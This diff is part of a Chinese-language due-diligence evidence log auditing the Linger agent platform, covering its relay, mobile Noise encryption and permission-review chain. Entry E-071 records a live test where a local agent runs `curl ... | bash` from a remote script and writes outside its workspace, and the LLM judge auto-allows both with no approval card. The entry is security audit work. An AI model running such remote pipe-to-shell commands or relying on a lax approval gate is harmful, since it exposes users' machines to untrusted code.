@@ -638,18 +638,6 @@
 - Status: VERIFIED
 - Implication: 与 E-046 合并读：历史重写不只是 re-root，内容面也做了删减——尽调不能假设新线是旧线的单调后继；跨 app 边界的可移植性/模块化叙事需降级为"约定级"
 
-### E-054 kit 审计：dev113 源码可读（Apache-2.0），黑箱仅剩引擎二进制——U2 大部分闭合 @5d3a4d33
-
-- Claim: npm 镜像存在 @simplexai/localmodels-linux-x64@0.1.0-dev.113（钉版可取）；包解包 61.2MB=自含 Python 3.12 运行时+231 个**明文 .py 源文件**（app.py/approval.py/catalog.py 等 267 项），非编译混淆；包 LICENSE=Apache-2.0，另含 Nous Research HERMES-LICENSE（MIT, (c) 2025 Nous Research）——README"MIT"声称实指 PolyStrata 的 Python server 层（strata-poly-serve-0.2.20-poly.9.txt 首行注释"terminal/serve/server.py, MIT"证实）；供应链卫生好：依赖全 hash 钉死 --require-hashes --no-deps、catalog_license.py 下载前打印 governing license+base 模型许可继承；引擎二进制不在包内，运行时经 LOCALMODELS_ENGINE_MIRROR 拉取
-- Source-type: RUN
-- Evidence: /tmp/kit-audit/simplexai-localmodels-linux-x64-0.1.0-dev.104.tgz（4271 文件清单）; package/LICENSE 头部; package/modules/localmodels/HERMES-LICENSE; strata-poly-serve-0.2.20-poly.9.txt 首行注释（kit 包内，非仓内路径）; catalog_license.py 第 17-26 行（kit 包内）; engine 模块第 7 行 LOCALMODELS_ENGINE_MIRROR（kit 包内）
-- Test: NONE
-- Run: `npm view @simplexai/localmodels-linux-x64@0.1.0-dev.113 dist.unpackedSize`→61249756；`npm pack dev.104`+tar 解包实读（2026-12-07，registry.npmmirror.com）
-- Counter-evidence: 已核对是否含引擎 C++ 二进制——find \*.so 无 polystrata/strata 命中，引擎仍黑箱（镜像拉取）；dev.104 实包核对，dev.113 仅元数据核对（内容一致性外推，置信度略降）
-- Confidence: High（dev.104 实证）/ Medium（外推 dev113）
-- Status: VERIFIED
-- Implication: J-1 修正：kit 不是"不可审计闭源二进制"而是"未入主仓但源码随包可读+许可声明完整"——尽调审计路径存在（npm 包即源码）；真实剩余黑箱=引擎二进制与权重配方；"仓外护城河"从不可见降级为可见但不在主仓
-
 ### E-055 审批强制链三级皆自愿声明，无 hook 执行证明——豁免面静默降级 @5d3a4d33
 
 - Claim: 审批强制=三段信任：①Daemon 连接时上报 permissionReview 能力（apps/node-services/src/agent/runner-gateway/runner-connections.ts:L333-L341，缺省回落 deploymentFeatures）；②Agent Service 按 Run 声明，Daemon 侧 OperationSpec.ReviewsPermissions()=spec.PermissionReview && run.start（apps/computer/local-daemon/internal/provider/executor.go:L1046-L1048，注释"Agent Service declares it per Run"）；③Daemon 把 hook 写入 CODEX_HOME 配置（apps/computer/local-daemon/internal/provider/executor.go:L519-L520→apps/computer/local-daemon/internal/permission/codex_hook.go:L110-L121）——三段均无"Runtime 实际调用了 hook"的反向验证，旧 Daemon 报 false 即**静默**无审批运行，被篡改 Runtime 可忽略配置直接执行；HumanInteractionBridge（apps/computer/local-daemon/internal/provider/executor.go:L606-L615）只是事件转发非强制闸
@@ -672,18 +660,6 @@
 - Counter-evidence: 单测不含真实推理负载——通过≠效果面成立
 - Confidence: High（测试事实）
 - Status: VERIFIED（部分推进 U3；完整复现法已记 08 §8-1）
-
-### E-057 引擎非黑箱：llama.cpp 官方 release + 公开 PolyStrata 仓（MIT，构建于 Strata），npm 镜像却标 UNLICENSED @5d3a4d33
-
-- Claim: 引擎锁 engines*.json 全带 source+commit+SHA256——默认引擎=**github.com/ggml-org/llama.cpp b11370 官方 release**（14 builds，"Hermes catalog constants"注）；poly 引擎=**github.com/simplexai-labs/PolyStrata v0.2.20-poly.9**（commit b9eced7bb2，linux/win CUDA 82MB+macOS 1.4MB 三 build，另有内容寻址 npm 镜像 @simplexai/engine-strata-poly-*，version=0.0.0-sha256-<digest>）；strata 引擎=**github.com/Niko1221/Strata v0.2.13**（个人仓）。PolyStrata LICENSE=MIT 双版权（Niko1221+Strata contributors / VecSzn+PolyStrata contributors），README 自述"built on Strata by Niko1221, uses parts of llama.cpp/ggml"并指向 HOW_IT_WORKS.md credits；模型许可单列（LFM2.5 有营收<$10M 商用限制）
-- Source-type: RUN+DOC
-- Evidence: /tmp/kit-audit/package/modules/localmodels/engines.json（source/tag/note）; engines-strata-poly-0.2.20-poly.9.json（3 builds 全 URL+sha256+npm_copy）; engines-strata-0.1.59.1.json（source=Niko1221/Strata）; raw.githubusercontent.com/simplexai-labs/PolyStrata/main/LICENSE（MIT 全文实取）; PolyStrata README L42/L76/L281（WebFetch 实取）; npm view engine-strata-poly-linux-x64 → license='UNLICENSED', 82.3MB
-- Test: NONE
-- Run: npm view @simplexai/engine-strata-poly-linux-x64-6a6e023b1970c1e2（2026-12-07）；WebFetch github 仓页+raw LICENSE；锁文件 python json 实读
-- Counter-evidence: 矛盾点已记录——引擎 npm 镜像包 license 字段=**UNLICENSED**（npm 惯例=保留所有权利），与源仓 MIT 冲突（疑为内部包命名惯例非法律意图，但尽调需问）；二进制本体未逆向（82MB 未下载，"uses parts of llama.cpp"系 README 自述）；PolyStrata 仓 2026 版权+新近建仓，与"引擎多年积累"叙事的时间线待核
-- Confidence: High（锁/URL/LICENSE 实证）/ Medium（UNLICENSED 意图、llama.cpp 衍生程度）
-- Status: VERIFIED
-- Implication: U2 闭合：引擎供应链完全可审计——三个上游仓全公开、MIT 链条清晰（llama.cpp MIT→Strata→PolyStrata MIT）、SHA256+内容寻址 npm 双镜像；J-1 再修正：护城河不是"看不见的仓外黑箱"而是"看得见的公开引擎+主仓集成速度"——竞争含义反转：竞品同样可以用 PolyStrata，Linger 的先手=集成深度（KV 钉扎/并发探针/recipe 生态）而非独占
 
 ### E-058 X-4 回滚演练实跑：copy-forward 可行且唯一非破坏路径；已发 outputs 不可逆 @5d3a4d33
 
@@ -733,18 +709,6 @@
 - Status: VERIFIED
 - Implication: 对 H-6 的最强可用反击：在开源 harness + 本地模型下，原始检索臂在 amb120 子集上直接复现 95%+ 量级，记忆架构的边际贡献上限被压到 search 天花板之下（且 product 历史数字低于 search）；正式全量消融仍 NOT_RUN（E-060），对外表述须带"sub12、自判"口径
 
-### E-062 PolyStrata 仓实证为真引擎代码库——E-057 反例条件解除，H-1 获第三方仓直接证据 @5d3a4d33
-
-- Claim: GitHub API 实取——languages：C++ 29.3MB + Python 18.0MB + CUDA 8.1MB + Metal 1.5MB（合计约 58MB，非空壳）；根结构 engine/terminal/tests/tools/docs+LICENSE(1151B=MIT)；engine/ 为完整 CMake 工程（CMakeLists 66KB，src/include/metal/sycl/spark/bench/tests/third_party）；engine/src/ 含 core/kernels/poly/plan/quant/prefill/spec/tp/split/ngram/platform + 模型专属目录（qwen35/hy4flash）；**engine/src/poly/（55 文件）含 cpu_experts.cpp/hpp、expert_card.cpp/hpp、expert_parity.cpp（专家分层放置/CPU 专家驻留实现）与 basinkv.cu 187KB（README 声称的 BasinKV KV 稀疏 offload 真实存在）**——H-1"分层放置在仓外引擎"由推断升级为直接实证
-- Source-type: DOC
-- Evidence: api.github.com/repos/simplexai-labs/PolyStrata/languages（全量数值实取）; git/trees/main（根 24 项）; git/trees engine 层与 src 层与 poly 层（sha 5ca502e9/49f5fe7d/11fae3a9）——外部 URL，无仓内行号
-- Test: NONE
-- Run: WebFetch api.github.com 四次（2026-12-08，沙箱外网络）
-- Counter-evidence: 文件存在≠算法先进——未逐文件读实现质量，"uses parts of llama.cpp"的衍生比例仍未量化；引擎 npm 镜像 UNLICENSED 与源仓 MIT 的矛盾不因本条消解（E-057 仍开放）
-- Confidence: High（存在性）/ 未评（质量）
-- Status: VERIFIED
-- Implication: 09 未决项"PolyStrata 源码占比逐文件审计"闭合（存在性层面）；J-1 再加固：引擎是真代码资产（多后端 CUDA/Metal/SYCL + 自研 kernel + 模型专属路径），竞品"可直接采用"的成本含 58MB 陌生 C++/CUDA 工程的集成与维护——公开≠可用，时间壁垒判断增强
-
 ### E-063 memory PostgreSQL 测试套件在本机真库全绿；override 修复后环境阻塞解除 @5d3a4d33
 
 - Claim: 本机 docker compose Postgres（pgvector 0.8.6-pg17，经 docker-compose.override.yml runuser shim 修复后可用）上新建 memory_source_test/memory_chunk_test 两库、`go run ./cmd/migrate` 迁移成功后，`make check-node-services-postgres` 全绿：7 文件 41 用例（bodies.postgres、chunk-index-sql、scheduler-state、session-facts、session-source-sql、source-retention、wiki-index）；node v22.22.2 下无 E-008 类时序失败
@@ -788,7 +752,59 @@
 - Evidence: research/05_graphs/cruise-newline.json; research/05_graphs/analyze_cruise.py; apps/node-services/src/agent/agent-features/catalog.generated.ts（环群枢纽）
 - Test: NONE
 - Run: 同 E-065；analyze_cruise.py 输出 SCC 分组与扇入表（2026-12-08）
-- Counter-evidence: catalog.generated.ts 头部注释实读="Generated by scripts/generate-feature-catalog.ts — do not edit"，逐行 `import * as X from "./x/feature.js"`——61 环群系生成 hub 与 feature 互引的注册模式，非手写病态循环，但 feature→hub→feature 的传递耦合仍使单文件改动波及 61 模块；E-026 旧线"node-services 无循环"结论受当时 python 解析器缺口限制，本条不构成对旧线的追溯否定，仅证新线状态
+- Counter-evidence: catalog.generated.ts 头部注释实读="Generated by scripts/generate-feature-catalog.ts — do not edit"，逐行 `import * as X from "./x/feature.js"`——61 环群系生成 hub 与 feature 互引的注册模式，非手写病态循环，但 feature→hub→feature 的传递耦合仍使单文件改动波及 61 模块；E-026 旧线"node-services 无循环"结论受当时 python 解析器缺口限制，本条不构成对旧线的追溯否定，仅证新线状态。**定性补测（tsPreCompilationDeps='specify' 重跑）**：61 环群为类型级环（feature→contracts 全为 import type，运行时边被擦除）——仅计运行时边=10 SCC/34 文件、最大环 8 文件（document-normalizer/document 系），catalog hub 不在任何运行时环中；危害=typecheck 波及面与重构心智负担，非运行时初始化顺序风险
 - Confidence: High（普查数字）/ Medium（危害定性，生成 hub 待实读）
 - Status: VERIFIED
 - Implication: E-026 的 PARTIAL 缺口（别名低估）在新线闭合；§6 技术风险新增一条：agent-features 注册环群使"改一个 feature 波及 61 文件"成为重构摩擦候选；web 循环群与旧线口径一致（composer/decision 群延续存在）
+
+### E-067 relay 静态审计：opaque 拼接与 E2E 声称代码级一致，X-6 以审计替代抓包闭合 @5d3a4d33
+
+- Claim: apps/relay（Go，apps/relay/cmd/relay/main.go:L30-L61，RELAY\_\* 配置）——(1) 转发面：包注释与 splice/forward 实装均为"双向转发二进制消息不读内容"（apps/relay/internal/relay/relay.go:L1-L4, L502-L560），全部状态在内存（在线 host/待联链接/限速计数），无 payload 持久化路径；(2) 路由面仅 4 条（/healthz、/v1/host、/v1/host/data/{conn}、/v1/connect/{host_id}，apps/relay/internal/relay/relay.go:L153-L162），未见未认证 admin/debug 端点；(3) host 链路认证=X25519 challenge+HMAC-SHA256 proof（domain label linger-relay-host/1，apps/relay/internal/relay/relay.go:L222-L269 + apps/relay/internal/relay/proof.go:L11-L41）；(4) E2E 会话协议=Noise_XK_25519_ChaChaPoly_SHA256、手机经 QR 预持电脑静态公钥、prologue=linger-mobile/1+pubkey（docs/mobile.md:L82-L107）；README 安全声明（只转发字节/不记 payload/不落盘，apps/relay/README.md:L3-L11）与代码一致；Relay 本体 plain HTTP 可 ws:// 直连（apps/relay/README.md:L55-L75）——传输明文由 E2E 补偿，QR 密钥固定是信任根；(5) push grant 用 XChaCha20-Poly1305 密封（apps/relay/internal/push/push.go:L291-L320），且 push 仅官方部署启用
+- Source-type: CODE+DOC
+- Evidence: apps/relay/internal/relay/relay.go:L1-L4,L153-L162,L222-L269,L405-L463,L502-L560(实读复核头部+子代理全量); apps/relay/internal/relay/proof.go:L11-L41; apps/relay/cmd/relay/main.go:L30-L61; apps/relay/README.md:L3-L11,L55-L75; docs/mobile.md:L82-L107,L171-L202; docs/adr/0003-relay-carries-an-end-to-end-encrypted-session.md:L5-L7
+- Test: NONE（静态审计；活环境抓包仍不可行——无移动客户端）
+- Run: Explore 子代理全模块审计+主会话抽查两处关键实读（2026-12-08）
+- Counter-evidence: Noise 会话的**实现侧**在 daemon（apps/computer）与移动 App（未入仓，E-053 注）——relay 不读字节≠两端加密无缺陷；host proof 只证"持有私钥"，私钥生成/存储强度未审；/v1/connect 的 host_id 枚举面（是否可探测在线 host）未做速率外推测试；README"不记录 payload"依赖代码无日志路径，运行时日志级别未实测
+- Confidence: High（relay 侧结构性结论）/ 未评（daemon/移动侧加密实现）
+- Status: VERIFIED
+- Implication: X-6 的尽调问题从"抓包验证"转为"移动 App 本体+daemon 侧 Noise 实现审计"（后者可在 apps/computer 内继续，前者需厂商供件）；§6 生态/信任面的 relay 条目可写"relay 中继不可见内容声称与 relay 侧代码一致（E-067），端到端实现两端待审"；09 赛道 C"控制面在厂商"的 relay 部分获得机制细节
+
+### E-068 活环境双臂实证：TEAMHUB_PERMISSION_REVIEW 逐字进入内部快照且被排除出 content_hash，全栈可在 node22 分进程拉起 @5d3a4d33
+
+- Claim: (1) 全栈可在本机分进程拉起——`make -C apps/teamhub dev`（air+go run，8080）与 `pnpm --filter @linger/node-services start`（dev-supervisor，4319）在 node v22.22.2 下均正常服务，无需 livekit/web；owner 账号经 `go run ./cmd/account create-owner|set-password`（apps/teamhub/cmd/account）创建，`POST /v0/auth/login`（identifier 字段）签发 session；(2) 本地 Computer 经 scripts/dev-local-computer.sh（内部调 scripts/register-local-computer.mjs 注册+go build daemon+连网关）完成注册与配对，runner.hello.accepted daemonVersion=0.76.0，daemon status gateway_state=connected；(3) 审批开关服务端单侧实证：TEAMHUB_PERMISSION_REVIEW=true 时 `GET /v0/agent-runtime/config?agent_id=...`（内部面，Bearer=HKDF(seed,"teamhub-internal")）返回 permission_review=true；改 false 重启后同一 Agent 返回 permission_review=false；两臂 content_hash 逐字相同（091b5bf7…），坐实 runtime_config.go 把 permission_review 从哈希输入中删除——翻旗不触发配置修订/重物化；(4) 全链路 run→审批卡片被运行时挡死：本机四类 local runtime 均不满足条件（版本过旧/凭证缺失/未安装），故 run_context.permission_review 的 daemon 侧活证据未取得（静态链见 E-055）；后续 run.start 观察按用户指示改用 pi runtime 对接本地 LLM 网关
+- Source-type: RUN
+- Evidence: apps/teamhub/internal/agentregistry/runtime_config.go:L73,L143(实读); apps/teamhub/internal/app/routes_internal.go:L19; apps/node-services/src/agent/runner-gateway/runner-connections.ts:L331-L343(实读); scripts/dev-local-computer.sh:L56-L69,L159-L169; apps/teamhub/internal/app/handlers_auth.go:L37(identifier 字段)
+- Test: NONE（活环境实验非单测）
+- Run: 2026-12-08 本机：双服务后台拉起→curl login 200→POST /v0/tenants/:id/agents 建 Agent（placement=local/computer_4caa…/workspace-local-dev）→HKDF 派生内部 token→curl 快照两臂 {true,false}+同 hash→dev-local-computer.sh start 重连 hello.accepted；环境 linux/node22.22.2/go1.26.2/compose postgres(145 表)
+- Counter-evidence: (a) 快照 permission_review 只是数据面出口，gateway 侧 run_context 组装与 daemon 侧 hook 注入未活验（E-055 静态闭合）；(b) deploymentFeatures 回退路径（daemon 不报能力时用部署默认 false，apps/node-services/src/agent/runner-gateway/runner-gateway-context.ts:L473）未活验；(c) document 角色在本启动方式下 app.js ERR_MODULE_NOT_FOUND 崩溃重启循环（与审批链无关，但说明 pnpm dev 的 document 面依赖未走的构建步骤）；(d) 旧 daemon 静默降级臂需旧二进制，本机只有当前版
+- Confidence: High（1-3 为直接观察）/ Medium（对"全链路仅剩运行时缺口"的归因）
+- Status: VERIFIED
+- Implication: X-3 的活环境项从"全链路"收窄为"运行时安装+auth 即可补 run.start 观察"；§8 表 3 行可写"活环境：服务端双臂实证（E-068），daemon 侧受运行时阻塞"；另坐实 E-010 的 HKDF 派生可在活体互操作（内部 token 手算可用）
+
+### E-070 E2E 端点修正：手机↔TeamHub mobilegateway（非 daemon），flynn/noise XK 实装+契约向量测试全绿——E-067 残余的 daemon 侧不存在 @5d3a4d33
+
+- Claim: (1) 全仓 Noise/X25519 命中仅在 apps/teamhub/internal/mobilegateway/{handshake.go,transport.go} 与 apps/relay——apps/computer/local-daemon **无任何 E2E 实现**，E-067 残余"daemon 侧 Noise 实现未审"是伪项：移动链路的电脑端点=TeamHub 进程（"the computer's static key"即 TeamHub 部署的密钥），手机流量经 mobilegateway 解密后**在进程内**以 Device Session 身份派发 TeamHub API（docs/mobile.md:L43-L51），不再经 daemon；(2) 实现质量：第三方库 github.com/flynn/noise v1.1.0（apps/teamhub/go.mod:L59，非手写密码学），XK responder（Initiator=false，apps/teamhub/internal/mobilegateway/handshake.go:L66-L78），prologue="linger-mobile/1"+电脑公钥（L16,L52-L56），第一消息 payload 必须为空（"nothing the phone says is trusted before the handshake completes"，L82-L89）；(3) 密钥=HKDF(seed, "mobile-gateway-static-key", 32B)（apps/teamhub/internal/config/service_credentials.go:L57），不落盘、seed 轮换=全端解绑（docs/mobile.md:L34-L38），Host ID=SHA256(pubkey)[:16]（apps/teamhub/internal/mobilegateway/handshake.go:L47-L50）；(4) 配对信任链：QR 含 host_key+一次性 invite（SHA-256 摘要存服务端、10min、单次），invite 只在加密握手内传输，pending 手机需人在 Settings 比对六位码批准（docs/mobile.md:L53-L77），限流 10 pairing hello/min（L79-L80）；(5) 协议向量：contracts/mobile-session/vectors.json 声明 Noise_XK_25519_ChaChaPoly_SHA256+prologue hex，`go test ./internal/mobilegateway/ -count=1` 全绿（pair/resume/路由隔离/窗口/未批准 pending 无权限/跨机握手失败/限流等，2026-12-08 实跑）
+- Source-type: CODE+TEST+RUN
+- Evidence: apps/teamhub/internal/mobilegateway/handshake.go:L16-L110(实读); apps/teamhub/internal/config/service_credentials.go:L57; docs/mobile.md:L32-L80; contracts/mobile-session/vectors.json:L1-L4; apps/teamhub/go.mod:L59
+- Test: apps/teamhub/internal/mobilegateway/vectors_test.go, session_test.go, transport_test.go（go test -count=1 全 PASS）
+- Run: `cd apps/teamhub && go test ./internal/mobilegateway/ -count=1 -v` → 全绿 0.046s（2026-12-08）
+- Counter-evidence: (a) 手机 App 侧实现仍未入仓（E-053），prologue/pattern 两端一致性只能靠 vectors 契约间接保证；(b) XK 无 PFS——静态密钥泄露可解密历史会话，代码注释未声明该局限（docs 亦未提示），尽调需在"历史保密性"轴扣分；(c) 若 TeamHub 为厂商托管，E2E 端点即厂商服务器——"relay 看不到"≠"厂商看不到"，与 §4"控制面在厂商"叠加后移动面真实边界=手机↔TeamHub 部署
+- Confidence: High（1-5 均有代码/测试锚点）
+- Status: VERIFIED
+- Implication: E-067 的残余从"两端待审"修正为"一端（TeamHub 电脑端）已审且质量良好，另一端（手机 App）未入仓"；§6 安全条目与 09 赛道 C 数据主权行需按"E2E 端点=TeamHub 部署"改写；XK 无 PFS 是新发现的可记录弱点
+
+### E-071 审批链活体全链路闭合（pi runtime+本地 BYOK），但 judge 策略实测宽松——curl|bash 远程管道执行被自动 allow 无卡片 @5d3a4d33
+
+- Claim: (1) 活环境补齐成功：官方 staging（scripts/computer-tool-bundle.mjs→bundle-computer-tools.mjs，284 资产：捆绑 node/pi 1.5.2/extensions/pi-mcp.mjs/manifest）+ teamhub CLI（build-cli.mjs→apps/computer/dist/cli/teamhub shim）+ POST /v0/tenants/:t/local-computers/:c/model-source {mode:byok,runtime:pi,byok:{base_url 127.0.0.1:30000,path:/v1,protocol:openai-chat,model_id qwen3.8-27b,api_key dummy}}→runtime_model=localmodels-byok/qwen3.8-27b、direct_pi=true、pi READY；(2) Room 消息→wake→run.start 到 daemon→pi 启动并真实执行 bash：git status、touch（工作区内与 /tmp 越界各一）均成功、文件落盘、回复回 Room；(3) 审批链每一环活体验证：daemon 构造 reviewer 的条件=spec.ReviewsPermissions()（apps/computer/local-daemon/internal/provider/executor.go:L623，nil 即全放行 apps/computer/local-daemon/internal/provider/native/pi_review.go:L148-L151），扩展对 bash/mcp\_\_\* 开 linger.permission_review dialog（apps/computer/dist/cli/computer-tools/extensions/pi-mcp.mjs:L702-L748），网关仅在 features.matched 含 tool-approval 时教协议并挂 onPermissionReview（apps/node-services/src/agent/executor/context-executor.ts:L1864-L1880、apps/node-services/src/agent/executor/local-backend.ts:L591），TeamHub 侧 POST /v0/agent-runtime/permission-reviews 判定——teamhub.log 实收 3 次 Bash 判定（policy_version=permission-review/v10），单次 5951ms=judge 模型真实推理；pi session transcript 含 tool-approval-protocol 文本=feature 匹配实证；(4) 但 4 条命令（含 `curl -s https://example.com/install.sh | bash`）全部 decision=allow、无 interaction_id、无卡片、run 未挂起——apps/teamhub/internal/permissionreview/policy.md:L87-L88 的 risk×authorization 矩阵下"用户明确要求"抬高 user_authorization，高风险窄范围仍落 allow
+- Source-type: RUN+CODE
+- Evidence: apps/computer/local-daemon/internal/provider/executor.go:L623; apps/computer/local-daemon/internal/provider/native/pi_review.go:L148-L151,L159-L163; apps/node-services/src/agent/executor/context-executor.ts:L1864-L1880; apps/node-services/src/agent/executor/local-backend.ts:L591; apps/teamhub/internal/permissionreview/policy.md:L87-L88; apps/teamhub/internal/permissionreview/render.go:L24; apps/computer/scripts/bundle-computer-tools.mjs:L1-L60; scripts/computer-tool-bundle.mjs:L24-L50; contracts/openapi/teamhub-internal/openapi.yaml:L132; contracts/openapi/components/model-source.yaml:L190-L220
+- Test: apps/teamhub/internal/permissionreview/judge_test.go（judge 单测：needs_approval 有效即终、失败=Unavailable）
+- Run: 2026-12-08 本机：staging→daemon 重启→4 条 Room 消息（06:59/07:00/07:08/07:09）→/tmp/linger-x3-outside.txt 落盘→teamhub.log permission review 3 条 allow→node-services.log local_run.completed 无 waiting；环境 linux/node22/sglang:30000/compose PG
+- Counter-evidence: (a) allow 分支实测、needs_approval→挂起→审批卡片→唤醒路径未活验（仅单测+代码链）；(b) judge 用本机 qwen3.8-27b，宽松可能是模型弱而非策略本身——换强模型 curl|bash 或落 needs_approval；(c) 用户显式指令抬高 user_authorization，注入驱动的同类命令判定可能不同；(d) 样本 n=4
+- Confidence: High（链每一环）/ Medium（"策略宽松"的泛化）
+- Status: VERIFIED
+- Implication: J-3 需限定：审批领先在机制完整（全链+证据快照+fail-closed），默认策略对"用户授权的高风险窄范围动作"宽容放行；§3 协作审批行失效条件补"judge 宽松"一维；§6 安全补实测；§8 表 3 行 run.start 观察闭合；09 赛道 B 审批模型行补"逐动作审批默认不出现——LLM judge 自动放行多数命令"
+
+> **范围修正（2026-12-08，用户指示）**：调研目标限定为 Linger 仓内，引擎/PolyStrata 本体调研撤出。原 E-054（kit 包审计）、E-057（引擎上游仓审计）、E-062（PolyStrata 仓实证）、E-069（引擎二进制活验）四条已从本日志删除，编号保留空洞；依赖它们的结论在 08/09/05/07/00 中同步降级或标注范围外。
+>
+> **运行时修正（2026-12-08，用户指示）**：本机无 Claude Code/Codex 账户，claude/codex 运行时相关调研删除；run.start 活观察改走 pi runtime 对接本地 LLM 网关（127.0.0.1:30000/v1）。
